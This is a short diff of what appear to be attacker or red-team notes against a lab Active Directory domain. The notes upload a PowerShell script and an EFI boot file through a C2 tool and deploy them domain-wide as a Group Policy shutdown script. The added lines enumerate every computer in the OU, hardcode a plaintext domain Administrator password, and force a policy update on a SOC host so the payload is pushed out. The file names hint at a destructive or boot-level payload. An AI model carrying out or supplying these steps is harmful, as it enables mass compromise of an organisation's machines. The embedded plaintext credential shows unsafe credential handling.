@@ -179,3 +179,11 @@ upload C2-app/PS1-er/EFI/ItsOverBuddy.ps1
 upload C2-app/PS1-er/EFI/boot_hello_text.efi
 
 CMD -> shutdownGPO.ps1 -SourceScript ItsOverBuddy.ps1 -SourceExtraFile boot_hello_text.efi
+
+$clients=(Get-ADComputer -Filter "*" -SearchBase "OU=NVIDIA,DC=corp,DC=nvidia,DC=test").name
+
+$user = "NVIDIA\Administrator"
+$pass = ConvertTo-SecureString "Superhemmelig123!" -AsPlainText -Force
+$cred = New-Object System.Management.Automation.PSCredential ($user, $pass)
+
+Invoke-Command -ComputerName "SOC-02" -ScriptBlock { gpupdate /force } -Credential $cred -ThrottleLimit 32
